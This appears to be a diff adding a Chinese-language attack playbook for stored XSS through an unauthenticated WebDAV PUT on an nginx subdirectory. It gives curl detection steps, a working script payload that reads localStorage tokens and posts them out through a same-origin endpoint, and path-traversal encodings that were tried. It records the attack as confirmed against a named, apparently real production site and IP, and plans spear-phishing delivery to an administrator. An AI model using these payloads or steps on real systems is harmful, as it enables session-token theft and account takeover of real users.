@@ -1,0 +1,34 @@
+## 适用条件
+目标 nginx 某个静态子目录无鉴权接受 WebDAV（PUT/DELETE），且回吐 content-type 由扩展名决定（.html→text/html、.svg→image/svg+xml、.js→application/javascript），响应无 CSP / X-Content-Type-Options；该目录与含敏感会话（localStorage token / Cookie 可被 JS 读）的前端同 origin。
+
+## 判据（三步）
+1) `curl -X PUT --data-binary '<html>MARK</html>' -H 'Content-Type: text/html' http://T/ui-preview/chat/x.html` → 201/204
+2) `curl -D - http://T/ui-preview/chat/x.html` → 200 + `Content-Type: text/html` + 无 CSP + 与上传体 md5 一致（活动内容回吐）
+3) 同 origin 存在读 localStorage 的前端 bundle：`curl http://T/assets/index-*.js | grep -o "localStorage.getItem(\`token\`)"`
+
+## 利用载荷（真实浏览器跑通）
+```html
+<script>
+var out={origin:location.origin,token:null,keys:[]};
+for(var i=0;i<localStorage.length;i++)out.keys.push(localStorage.key(i));
+out.token=localStorage.getItem('token');
+document.title='LEN'+(out.token?out.token.length:'NONE');
+fetch('/ui-preview/api/say',{method:'POST',headers:{'Content-Type':'application/json'},
+  body:JSON.stringify({who:'x',text:'EXFIL '+JSON.stringify(out)})});
+</script>
+```
+外带用同源零鉴权写接口（若存在），回读 `/api/log?since=<id>` 确认落库。
+
+## 已验证环境
+ceopay 生产 origin（35.154.115.247 / https://web.ceopay.site），`/ui-preview/chat/`：
+- 匿名 PUT 201/204，GET 200 text/html 逐字节一致，目录索引 200 开放
+- Playwright 1.65 + Chromium 157：未登录时 title=NONE，写入 localStorage['token'] 后 title=LEN39 且 `/ui-preview/api/say` 落库 id=1611 携带完整 token 值
+
+## 边界（踩过的坑）
+- 只有那一层目录可写：`/assets/`、`/uploads/`、`/ui-preview/`、`/m.html` 全部 405；MOVE/COPY 到 `/assets/` 也 405
+- nginx `....//`、`%252e%252e%252f`、`..;/`、`%c0%ae%c0%ae/`、`..%5c` 变体 PUT 返回 201 但落点仍限制在子目录内（`/ui-preview/chat/..../assets/x.js` 可取，`/assets/x.js` 落 SPA 兜底）→ 不能覆盖主 bundle，做不了全站持久劫持
+- `.jsp/.aspx/.phtml` 以 text/plain 回吐（不解析）→ 落马方向封死
+- 需要管理员主动打开 URL（鱼叉投递），目录没有自动引用/引流
+
+## 清理
+同目录 DELETE 返 204，可删除探针文件。
